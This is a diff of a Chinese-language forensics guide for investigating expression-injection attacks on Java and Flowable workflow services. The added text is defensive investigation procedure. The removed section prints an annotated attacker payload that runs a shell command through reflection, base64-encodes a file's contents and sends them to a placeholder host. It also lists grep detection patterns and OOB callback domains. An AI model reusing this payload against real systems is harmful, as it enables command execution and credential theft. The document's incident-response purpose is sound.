@@ -1,75 +1,61 @@
-# 应用层注入：主机侧全干净的另一种「被入侵」
+# 应用层注入与工作流取证
 
-`s hunt` 类主机层采集器按「落地文件/进程/账户」判分。攻击若全程走 HTTP，**磁盘上不会出现任何新文件**，主机层永远是次 CRITICAL。判「未发现入侵」之前必须扫应用日志。
+## 1. 锁定实例和时间窗
 
-## 先分清是 SSRF 还是表达式注入
+先按业务端口查 PID、进程属主及父子关系。同名服务的多个实例分别取证。统一主机、PM2、JVM、网关、数据库的时区，用同一次启动事件交叉校准。
 
-| 痕迹 | 平面 | 特征 |
-|---|---|---|
-| 应用把外部 URL 拿去做请求 | SSRF | 出网连接指向 `1u.ms`/`rbndr.us`/`nip.io`/`webhook.site`，feign 报 `Connect timed out` |
-| 请求参数里的字符串被当表达式执行 | EL/SpEL/OGNL 注入 | 日志里出现 `''.getClass().forName(...)`、`Runtime.getRuntime().exec`、`newInstance('http://...')` |
-| 参数值成了 shell 命令 | 命令注入 | `;`/`$(...)`/`|` 直接出现在业务参数里，日志里有 `sh -c` |
-
-## 表达式注入的取证：去哪个文件里找
-
-Java 服务的业务异常常被一个 `ErrorVisitAspect` 类整包打印，**整个 POST 请求体都落在 error.log 里**（包括攻击者塞的表达式）。所以：
-
-```
-grep -c "getClass().forName"  <svc>/error.log           # 注入次数，>0 即已尝试执行
-grep -c "Runtime.getRuntime().exec" <svc>/*.log        # 强特征
-grep -o "访问接口\[/[a-z:_]*\]" <svc>/error.log | sort | uniq -c   # 哪个接口被注入
+```bash
+date -Is
+ss -lntp
+ps -p "$pid" -o pid,ppid,user,lstart,etime,comm
+pstree -pT "$pid"
+ls -l /proc/"$pid"/fd | grep -E '\.log'
+tr '\0' '\n' < /proc/"$pid"/environ | grep -E '^pm_(out|err)_log_path='
 ```
 
-- 日志路径从进程 fd 反查，不凭经验拼：`ls -l /proc/<pid>/fd | grep '\.log'`。本类服务形如
-  `/opt/app/log/<product>/<svc>/<port>/{access,error,request}.log`。
-- 判读：`ErrorVisitAspect` 里那条 `访问接口[/strategy]出错` 后面跟的 `参数[{headers:…,body:{…}}]` 就是注入点原文。**不要把整包大 blob 抄进报告**，用 `grep -o` 拆字段取三样：发起 IP、外联目标、执行的命令。
-- 「表达式求值失败」条数（`Error while evaluating expression`）与「注入尝试」条数要分开报：前者只能证明**试过**，后者（有 `sh -c` 子进程存活）才能证明**执行过**。
+按窗口覆盖 access、error、PM2 输出、轮转日志及上游调用方。先用 `grep -aEc 'ErrorVisitAspect|FlowableException|ELException|JuelExpression|java\.lang\.Runtime|UnknownServiceException' "$log"` 定位文件，再按 tid 去重和回查。异常切面可能记录完整请求头和请求体，输出仅保留脱敏字段。关键字行数不能代表请求数。对比正常日基线，避免高频权限错误掩盖低频异常。外部 URL 请求、表达式求值、系统命令执行分别查证。
 
-## 「正在发生」的硬证据：挂挂在业务进程下的 `sh -c` 子进程
+## 2. 将业务超时关联到进程
 
-GC 不会回收这些子进程，它们会带着不同的 `etime` 一直挂着。
+先检查已有线程转储。允许 JVM 诊断且负载可承受时，用对应 JDK 的 `timeout 10 "$JAVA_HOME/bin/jcmd" "$pid" Thread.print -l` 获取现场。Attach 可能创建套接字并短暂停顿。按线程标题切段，每个线程对每类阻塞只计一次，重复栈帧不能累加为线程数。
 
+- 分组看 Druid `getConnectionInternal`、`takeLast` 等候连接的线程，另查事务栈中同时出现工作流求值、业务入口和阻塞读取的线程。结合连接池活跃数、上限及上游超时判断，不用 TCP 连接数推断借出连接数。
+- 用 `ps --ppid "$pid" -o pid,ppid,user,lstart,comm`、`readlink /proc/"$child"/fd/0`、`ps -p "$child" -o pid,wchan,comm` 核实子进程。受控环境内按 NUL 分隔检查真实 argv，禁止重放命令。命令字符串中的文件名可能仅是 shell 位置参数，读取程序可能仍在等待标准输入。管道等待不能证明文件已读或未读。
+- 请求体包含表达式只证明提交。求值异常可能发生在已有副作用之后。用匹配的子进程参数、属主、启动时间、线程栈和请求日志交叉确认执行。文件打开与读取、外联尝试、成功传输分别找审计、流量或代理证据。异常文本出现 URL、当前无连接、封禁后的状态均无法证明历史传输结果。敏感凭据按可能暴露提出轮换，报告单列泄露是否证实。
+
+## 3. 区分入口来源、执行触发方与外联目标
+
+1. 用 `grep -aF -- "$tid" "$log"` 在受限环境内关联请求开始、调用链、异常及响应。阻塞请求可能到关停时才集中打印错误，按开始记录、子进程启动和结束时间重建时间线。操作后补采迟到日志，保留原快照。
+2. 分开记录策略提交者和后续触发策略的业务请求。核对业务错误码、审计日志及落库结果，失败提交不能归为已写入。内部 RPC 路径还要经网关映射才能确认公网入口。
+3. 提取请求 ID、租户、CF-Ray、CF-Connecting-IP、X-Forwarded-For、X-Real-IP。核实可信代理是否覆盖客户端传入头，再用 Ray ID、时间和路径与边缘日志核对。多个头相同可能来自同一次复制，仅有应用日志时写「请求头记录的来源」。载荷中的目的地址单列，不把它当作入站 IP。
+
+## 4. 从源码追到持久化数据
+
+先在项目目录搜索 `saveAndDeployModel|addCategoryDeploy|getByCategory|startProcessInstanceById|@TableName|@TableField|@Document`。用 `unzip -Z1 "$jar"` 定位运行包中的 `BOOT-INF/lib`，通过 `unzip -p "$jar" "$member"` 读取内嵌 JAR，在本地用 `zipfile.ZipFile(io.BytesIO(...))` 检查 Mapper XML、实体注解和服务类。常量命中仅说明符号存在，关键分支用源码及相应版本字节码核对。区分源码映射、部署包确认和生产记录命中。
+
+UBS Flowable 排查顺序（按部署版本复核）
+
+1. 从 `StrategyServiceImpl` 的创建与更新追到 `strategy.process_node_json` 中的审批节点及审批人，另查 `sign_person_json`、`strategy_rule.rule` 和 `strategy_decision.process_node_json`。保留逻辑删除记录。以 `team_id` 和 `strategy_id` 关联规则。核实哪些决策类型会部署流程。用 `rg -n 'S0016|checkStrategyEnableCreated|baseMapper.insert|saveAndDeployModel'` 比对错误码抛出位置与写入顺序。若新增请求在额度检查阶段返回 S0016，该调用尚未写入。追查更早的创建、更新及其他实例上的成功操作，不要按失败请求里的名称或团队整批删除。
+2. 跟进 `FlowModelService` 的单人审批人映射和多人参数映射。查 `flw_category_param.model_id` 对应的 `param_key`、`param_value`。核对 `FlowServiceImpl` 如何把参数作为运行变量传给引擎。普通流程也会包含表达式，需结合字段语义判读。
+3. 先用 `information_schema.columns` 核对库、大小写、表前缀和类型。绑定团队参数后查当前映射，先返回元数据，避免在主库全表转换 BLOB。
+
+```sql
+SELECT s.team_id, s.id, s.is_delete, d.model_id, d.deploy_id,
+       p.ID_ AS proc_def_id, b.ID_ AS resource_id, b.NAME_
+FROM strategy s
+LEFT JOIN flw_category_deploy d
+  ON d.team_id = s.team_id AND d.category_id = s.id
+LEFT JOIN ACT_RE_PROCDEF p ON p.DEPLOYMENT_ID_ = d.deploy_id
+LEFT JOIN ACT_GE_BYTEARRAY b
+  ON b.DEPLOYMENT_ID_ = p.DEPLOYMENT_ID_ AND b.NAME_ = p.RESOURCE_NAME_
+WHERE s.team_id = ?
 ```
-ps -eo pid,ppid,etime,args | grep '[h]ead -c '
-ps -eo args | grep -c '[h]ead -c '     # 越积越多 = 逐次 exec，不是定时任务
-cat /proc/loadavg                      # 从 0.3 爬升到 4.9 是最好的旁证
-```
 
-为什么不能当定时任务：父进程是业务 Java 进程（`ppid` == 该 JVM），`crontab`/`systemd` 里查无此条，`bash_history` 也是 0。定时任务会有固定间隔和稳定个数，这里只有「每一轮注入多一条、越积越多」。
+4. 分开核对 `ACT_RE_MODEL.EDITOR_SOURCE_VALUE_ID_` 指向的模型资源及实际部署的 BPMN。当前映射可能先删后插，按时间窗、租户和 `ACT_RE_DEPLOYMENT.CATEGORY_` 反查历史部署，先确认当前代码把策略 ID 写入该字段。分批只读检查限定资源，不执行 XML 或表达式。检查运行中实例、历史变量及缓存版本，禁止靠删审批节点恢复交易。
+5. 根据 `@Document` 定位 MongoDB `strategy_log`。核对 BSON 类型后按 `teamId`、`bizId`、`logCategory` 查 `handler`、`handleTime`、`ip`、`deviceId`，与业务写入和部署时间交叉验证。日志缺失或事务回滚时保留不确定性。
 
-## 攻击载荷拆解（Java 表达式注入的典型形态）
+6. 生成处置候选清单前，按 `ACT_RU_EXECUTION.PROC_DEF_ID_` 关联每个命中的流程定义，用 `COUNT(DISTINCT PROC_INST_ID_)` 统计在途实例，避免多分支重复计数。关联业务订单，分别列出待审核和待签名影响。核对 `StrategyServiceImpl.open/remove`、`removeCache`、`historyDataBack` 和实体 `@TableLogic`。禁用可能驳回在途业务，逻辑删除可能保留引擎部署，直接改状态会绕过缓存和审计。逐项列出业务 ID、模型、部署、流程定义、候选原因及恢复所需快照，保留审计记录。
 
-```
-''.getClass().forName('java.net.URL')        // Class.forName 绕开静态引用
-  .getConstructor(''.getClass()).newInstance('http://<ip>:<port>/x?d='.concat(
-     getClass().forName('java.util.Base64').getMethod('getEncoder')        // 把外传内容 base64
-     .invoke(null).encodeToString(
-       getClass().forName('java.util.Scanner')                             // 读命令 stdout
-       .getConstructor(getClass().forName('java.io.InputStream')).newInstance(
-         getClass().forName('java.lang.Runtime').getMethod('exec', ''.getClass())
-         .invoke(getClass().forName('java.lang.Runtime').getMethod('getRuntime').invoke(null),
-                 '/bin/sh -c head -c 3000 <目标文件>').getInputStream())
-       .useDelimiter('\\A').next().getBytes()
-     )
-  )).getContent() != null ? '…' : 'exfilbad'
-```
+## 5. 取证交接
 
-判读要点：
-- 这是 **OOB（带外）** 型载荷 —— 响应里看不到结果，只能用 `getContent() != null` 之类的布尔吐到一个对象 ID 字段里（如 `signPersonList`）。**日志外传 URL 就是唯一的可观测点**。
-- `exfilbad` 这类字面量是轰针：出现它就说明表达式求值到了那一支。计数但不要把它当成「数据已泄露」的定论。
-- **外传递址目标是不可达的**：目标机连不上那个 IP:port 不代表没读文件——文件内容已经在服务器上被读进内存了。只能说「外传完成度无法判定」；不要写「未泄露」。
-
-## 被读走的文件 = 必轮换的凭据（不是加固项，是 P0）
-
-表达式里的 `head -c 3000 <file>` 说明攻击者已拿到该文件内容。要按文件内容列轮换清单：
-
-- `*.json` 里的 PM2 配置 → 含 `-Dxxx.password=` / 数据源凭据；
-- `/proc/self/environ` → JVM 进程环境变量里的所有密钥（`base64 -w0` 直接整块拿走）；
-- 入库检查：配置文件里的密码/密钥/DB 地址全部按已泄露处理。
-
-## 报告口径
-
-- 结论写「⚠️ 已失陷（正在/刚被利用）」或「已失陷，当前暂停」，不要写「脆弱性」或「建议」。
-- 先给**时间线**（按分钟聚合命中次数），让用户自己看攻击节奏；再给入口（接口 + 参数名 + 是否鉴权）；再给已执行命令列表（`sort | uniq -c`）；最后才给 P0/P1/P2。
-- 区分两件容易混淆的事：**入口还在不在**（攻击者下次还能进来）与**载荷执行过没有**（已执行 = 已失陷）。两者结论不同、处置也不同。
-- 所有 `grep` 打 access/error 日志一律带 `-a`（日志里混过乱码时普通 `grep` 只回 `Binary file … matches`，拿不到时间戳）。
+授权保存后使用 `umask 077` 和独立目录，记录来源、窗口、主机、进程、采集命令及截取范围。固定快照后生成 SHA-256 清单，校验传输前后每个文件和总数。校验仅证明副本一致。报告给出最后一次观测时间、已证实行为、未证实影响、业务状态与剩余风险。不要把一次快照描述成持续监控。
